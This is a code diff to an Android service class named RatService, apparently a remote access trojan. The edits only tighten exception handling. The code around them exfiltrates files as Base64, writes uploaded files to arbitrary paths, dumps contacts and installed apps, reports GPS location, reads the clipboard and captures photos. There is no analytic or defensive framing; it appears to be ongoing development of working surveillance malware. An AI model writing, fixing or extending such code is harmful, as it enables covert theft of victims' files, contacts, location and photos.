@@ -183,7 +183,7 @@ public class RatService extends Service {
                 result.put("data", Base64.encodeToString(data, Base64.NO_WRAP));
                 result.put("name", f.getName());
             } else result.put("error", "file not found");
-        } catch (Exception e) { result.put("error", e.getMessage()); }
+        } catch (Exception e) { try { result.put("error", e.getMessage()); } catch (Exception ignored) {} }
     }
 
     private void uploadFile(String path, String b64, JSONObject result) {
@@ -192,7 +192,7 @@ public class RatService extends Service {
             FileOutputStream fos = new FileOutputStream(path);
             fos.write(data); fos.close();
             result.put("ok", true);
-        } catch (Exception e) { result.put("error", e.getMessage()); }
+        } catch (Exception e) { try { result.put("error", e.getMessage()); } catch (Exception ignored) {} }
     }
 
     private JSONArray dumpContacts() {
@@ -243,7 +243,7 @@ public class RatService extends Service {
                 result.put("lat", loc.getLatitude());
                 result.put("lon", loc.getLongitude());
             } else result.put("error", "no location");
-        } catch (Exception e) { result.put("error", e.getMessage()); }
+        } catch (Exception e) { try { result.put("error", e.getMessage()); } catch (Exception ignored) {} }
     }
 
     private JSONArray dumpApps() {
@@ -268,7 +268,7 @@ public class RatService extends Service {
                 if (cs != null) text = cs.toString();
             }
             result.put("text", text);
-        } catch (Exception e) { result.put("text", ""); }
+        } catch (Exception e) { try { result.put("text", ""); } catch (Exception ignored) {} }
     }
 
     private String takePhotoBase64() {
